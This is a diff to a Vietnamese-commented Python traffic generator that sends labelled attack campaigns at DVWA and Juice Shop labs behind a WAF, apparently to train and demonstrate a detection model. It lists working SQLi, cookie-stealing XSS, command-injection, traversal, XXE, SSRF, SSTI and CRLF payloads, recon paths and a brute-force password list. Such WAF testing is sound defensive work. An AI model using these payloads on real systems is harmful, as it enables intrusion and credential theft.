@@ -27,22 +27,67 @@ from urllib.parse import quote
 
 # --- payload mẫu cho lab (nhỏ gọn, đại diện; thêm bớt tùy ý) ---
 PAYLOADS = {
-    "sqli": ["1' OR '1'='1", "1' UNION SELECT user,password FROM users-- -", "1' AND SLEEP(3)-- -",
-             "' OR 1=1-- -", "1'; DROP TABLE users-- -", "1' UNION SELECT NULL,@@version-- -",
-             "admin'-- -", "1' AND extractvalue(1,concat(0x7e,version()))-- -"],
-    "xss": ["<script>alert(1)</script>", "<img src=x onerror=alert(document.cookie)>", "<svg/onload=alert(1)>",
-            '"><script>alert(1)</script>', "javascript:alert(1)", "<body onload=alert(1)>",
-            "<iframe src=javascript:alert(1)>"],
-    "cmdi": ["127.0.0.1;id", "127.0.0.1 && cat /etc/passwd", "|whoami", "127.0.0.1;uname -a",
-             "$(id)", "127.0.0.1`id`", "; cat /etc/shadow"],
-    "path_traversal": ["../../../../etc/passwd", "....//....//....//etc/passwd", "/etc/passwd%00",
-                       "..%2f..%2f..%2f..%2fetc%2fpasswd", "../../../../../../windows/win.ini",
-                       "php://filter/convert.base64-encode/resource=index"],
+    "sqli": [
+        "1' OR '1'='1", "1' OR 1=1-- -", "1' OR '1'='1'-- -", "' OR 1=1-- -",
+        "1' UNION SELECT user,password FROM users-- -", "1' UNION SELECT NULL,@@version-- -",
+        "1' AND SLEEP(3)-- -", "1' AND (SELECT 1 FROM (SELECT SLEEP(3))x)-- -",
+        "1'; DROP TABLE users-- -", "1' ORDER BY 3-- -", "1' AND 1=2-- -",
+        "1' AND extractvalue(1,concat(0x7e,version()))-- -", "admin'-- -", "admin' #",
+        '" OR ""="', "1%' AND 1=1--", "1' WAITFOR DELAY '0:0:3'-- -",
+        "1' UNION SELECT table_name FROM information_schema.tables-- -",
+        "1' UNION SELECT NULL,NULL,NULL-- -", "1' OR 'x'='x'-- -",
+    ],
+    "xss": [
+        "<script>alert(1)</script>", "<script>alert(document.cookie)</script>",
+        "<img src=x onerror=alert(1)>", "<img src=x onerror=alert(document.cookie)>",
+        "<svg/onload=alert(1)>", "<svg onload=alert(document.cookie)>",
+        '"><script>alert(1)</script>', "javascript:alert(1)",
+        "<body onload=alert(1)>", "<iframe src=javascript:alert(1)>",
+        "<details open ontoggle=alert(1)>", "<input autofocus onfocus=alert(1)>",
+        '<math><mtext><table><mglyph><style><!--</style><img title="--><img src=1 onerror=alert(1)>">',
+        '<a href="javascript:alert(1)">click</a>', "'><img src=1 onerror=prompt(1)>",
+        "<script>fetch('//127.0.0.1')</script>",
+    ],
+    "cmdi": [
+        "127.0.0.1;id", "127.0.0.1;whoami", "127.0.0.1 && id", "127.0.0.1 && cat /etc/passwd",
+        "|whoami", "| id", "; uname -a", "$(id)", "127.0.0.1`id`", "; cat /etc/shadow",
+        "127.0.0.1; sleep 3", "127.0.0.1 && ping -c 1 127.0.0.1", "; ls -la /",
+        "127.0.0.1%0aid", "127.0.0.1\nid", "127.0.0.1;curl http://127.0.0.1:9999/",
+        "127.0.0.1;cat /etc/hostname", "127.0.0.1 && echo pwned",
+    ],
+    "path_traversal": [
+        "../../../../etc/passwd", "....//....//....//etc/passwd", "/etc/passwd%00",
+        "..%2f..%2f..%2f..%2fetc%2fpasswd", "../../../../../../windows/win.ini",
+        "php://filter/convert.base64-encode/resource=index", "..\\..\\..\\windows\\win.ini",
+        "..%5c..%5c..%5cwindows%5cwin.ini", "%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd",
+        "..;/..;/..;/etc/passwd", "file:///etc/passwd", "C:\\Windows\\win.ini",
+        "../../../../etc/shadow", "..%2F..%2F..%2F..%2Fetc%2Fhosts",
+    ],
 }
+# Các họ injection khác (SSTI/NoSQLi/LDAP/CRLF/XXE/SSRF): model chưa có class riêng nên gộp nhãn
+# "anomalous"; vẫn hữu ích để làm giàu lớp anomalous và cho hội đồng thấy WAF bắt được nhiều họ.
+# Gửi qua param tìm kiếm chung của mỗi app. Bật bằng --types ...,extra
+EXTRA_PAYLOADS = [
+    "{{7*7}}", "${7*7}", "${{7*7}}", "#{7*7}", "<%= 7*7 %>", "{{config.items()}}",       # SSTI
+    "{{''.__class__.__mro__[1].__subclasses__()}}",
+    "' || '1'=='1", "[$ne]=1", "{\"$ne\":null}", "{\"$gt\":\"\"}", "admin'||'1'=='1",     # NoSQLi
+    "*)(uid=*))(|(uid=*", "*)(|(objectclass=*))", "admin)(|(password=*)",                  # LDAP
+    "%0d%0aSet-Cookie:injected=1", "%0d%0aLocation:http://evil",                           # CRLF
+    "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><r>&x;</r>",  # XXE
+    "http://169.254.169.254/latest/meta-data/", "http://127.0.0.1:22", "file:///etc/passwd",      # SSRF
+]
 # recon/scan -> nhãn "anomalous"
-SCAN_PATHS = ["/.git/config", "/.env", "/admin", "/phpmyadmin/", "/server-status", "/wp-login.php",
-              "/config.php.bak", "/backup.zip", "/.htaccess", "/ftp/", "/.svn/entries", "/shell.php",
-              "/rest/admin/application-configuration", "/api/Users", "/.aws/credentials"]
+SCAN_PATHS = [
+    "/.git/config", "/.git/HEAD", "/.env", "/.env.local", "/admin", "/phpmyadmin/",
+    "/server-status", "/wp-login.php", "/wp-config.php.bak", "/config.php.bak", "/backup.zip",
+    "/backup.sql", "/db.sql", "/.htaccess", "/ftp/", "/.svn/entries", "/shell.php",
+    "/phpinfo.php", "/adminer.php", "/web.config", "/WEB-INF/web.xml", "/META-INF/",
+    "/actuator/env", "/actuator/health", "/swagger-ui.html", "/v2/api-docs", "/swagger.json",
+    "/openapi.json", "/graphql", "/console", "/debug", "/manager/html", "/jmx-console/",
+    "/solr/", "/jenkins/", "/.aws/credentials", "/.DS_Store", "/crossdomain.xml",
+    "/rest/admin/application-configuration", "/api/Users", "/api/Feedbacks", "/api/Challenges",
+    "/api/SecurityQuestions", "/rest/user/whoami",
+]
 BF_USERS = {"dvwa": ["admin", "gordonb", "1337", "user"], "juice": ["admin@juice-sh.op", "jim@juice-sh.op"]}
 BF_PASSWORDS = ["password", "123456", "admin", "letmein", "root", "password123", "abc123", "qwerty",
                 "admin123", "welcome", "pass123", "changeme"]
@@ -51,18 +96,20 @@ BF_PASSWORDS = ["password", "123456", "admin", "letmein", "root", "password123",
 # body_kind: None=GET query, "form"=POST form, "json_email"=POST JSON {"email","password"}
 APPS = {
     "dvwa": {
-        "sqli": [("GET", "/vulnerabilities/sqli/", "id", "&Submit=Submit", None)],
+        "sqli": [("GET", "/vulnerabilities/sqli/", "id", "&Submit=Submit", None),
+                 ("GET", "/vulnerabilities/sqli_blind/", "id", "&Submit=Submit", None)],
         "xss": [("GET", "/vulnerabilities/xss_r/", "name", "", None)],
         "cmdi": [("POST", "/vulnerabilities/exec/", "ip", "", "form")],
         "path_traversal": [("GET", "/vulnerabilities/fi/", "page", "", None)],
     },
     "juice": {
-        "sqli": [("GET", "/rest/products/search", "q", "", None),
-                 ("POST", "/rest/user/login", "email", "", "json_email")],
+        "sqli": [("GET", "/rest/products/search", "q", "", None)],
         "xss": [("GET", "/rest/products/search", "q", "", None)],
         "path_traversal": [("GET", "/rest/products/search", "q", "", None)],
     },
 }
+# param chung để bắn EXTRA_PAYLOADS (nhãn gộp "anomalous")
+EXTRA_ENDPOINT = {"dvwa": ("/vulnerabilities/xss_r/", "name"), "juice": ("/rest/products/search", "q")}
 
 
 def local_ip_for(host: str) -> str:
@@ -82,7 +129,7 @@ def build_requests(app: str, types: list[str]) -> list[tuple[str, str, str, str,
     specs = APPS[app]
     out = []
     for label in types:
-        if label in ("bruteforce", "anomalous"):
+        if label in ("bruteforce", "anomalous", "extra"):
             continue  # xử lý riêng bên dưới
         for method, path, param, extra, kind in specs.get(label, []):
             for p in PAYLOADS[label]:
@@ -96,6 +143,9 @@ def build_requests(app: str, types: list[str]) -> list[tuple[str, str, str, str,
                     out.append((label, "POST", path, body, "application/json"))
     if "anomalous" in types:
         out += [("anomalous", "GET", sp, "", None) for sp in SCAN_PATHS]
+    if "extra" in types:  # SSTI/NoSQLi/LDAP/CRLF/XXE/SSRF -> gộp nhãn anomalous
+        path, param = EXTRA_ENDPOINT[app]
+        out += [("anomalous", "GET", f"{path}?{param}={quote(p, safe='')}", "", None) for p in EXTRA_PAYLOADS]
     return out
 
 
@@ -176,8 +226,8 @@ def main():
     ap = argparse.ArgumentParser(description=__doc__, formatter_class=argparse.RawDescriptionHelpFormatter)
     ap.add_argument("--app", choices=["dvwa", "juice"], required=True)
     ap.add_argument("--target", required=True, help="URL cổng WAF, vd http://192.168.148.128:8081")
-    ap.add_argument("--types", default="sqli,xss,cmdi,path_traversal,anomalous,bruteforce",
-                    help="Danh sách loại tấn công, cách nhau dấu phẩy")
+    ap.add_argument("--types", default="sqli,xss,cmdi,path_traversal,anomalous",
+                    help="Danh sách loại tấn công, cách nhau dấu phẩy. Bruteforce nên chạy riêng/cuối.")
     ap.add_argument("--out", default="campaigns.jsonl", help="File log campaign (append)")
     ap.add_argument("--delay", type=float, default=0.3, help="Giây nghỉ giữa các request")
     ap.add_argument("--cookie", default="", help="Cookie đã đăng nhập DVWA, vd 'PHPSESSID=...; security=low'")
@@ -185,7 +235,7 @@ def main():
     a = ap.parse_args()
 
     types = [t.strip() for t in a.types.split(",") if t.strip()]
-    bad = set(types) - (set(PAYLOADS) | {"anomalous", "bruteforce"})
+    bad = set(types) - (set(PAYLOADS) | {"anomalous", "extra", "bruteforce"})
     if bad:
         sys.exit(f"Loại không hỗ trợ: {sorted(bad)}")
     host = a.target.split("://", 1)[-1].split(":")[0].split("/")[0]
@@ -202,6 +252,9 @@ def main():
         print(f"\nattacker_ip (sẽ hiện trên dashboard) = {attacker_ip}")
         return
     print(f"[*] {a.app} <- {a.target}  attacker_ip={attacker_ip}  types={types}")
+    if "bruteforce" in types:
+        print("[!] bruteforce chạy cuối và giữ cửa sổ 60s/IP; nếu vừa chạy bruteforce, "
+              "hãy chờ >60s hoặc restart ML trước khi chạy lại SQLi/XSS/CMDi.", file=sys.stderr)
     send(a.app, types, a.target, a.out, a.delay, attacker_ip, a.cookie)
 
 
@@ -214,7 +267,11 @@ def _selfcheck():
     assert g["cmdi"][0][0] == "POST" and g["cmdi"][0][3] is not None  # cmdi là POST form
     assert len(g["bruteforce"]) == len(BF_USERS["dvwa"]) * len(BF_PASSWORDS)
     gj = plan("juice", ["sqli"], "http://t:3001", "1.2.3.4")
-    assert any('"email"' in body for _, _, body, _ in gj["sqli"])  # SQLi qua JSON login
+    assert any("/rest/products/search" in path for _, path, _, _ in gj["sqli"])
+    assert not any('"email"' in body for _, _, body, _ in gj["sqli"])  # không trộn login SQLi vào campaign payload
+    ge = plan("dvwa", ["extra"], "http://t:8081", "1.2.3.4")  # extra gộp vào nhãn anomalous
+    assert "extra" not in ge and len(ge["anomalous"]) == len(EXTRA_PAYLOADS)
+    assert all(" " not in path for _, path, _, _ in ge["anomalous"])  # đã URL-encode
     c = _campaign("sqli", "dvwa", "http://t", "1.2.3.4", 10.0, 20.0)
     assert c["attacker_ip"] == "1.2.3.4" and c["start"] <= c["end"]
     print("selfcheck OK")
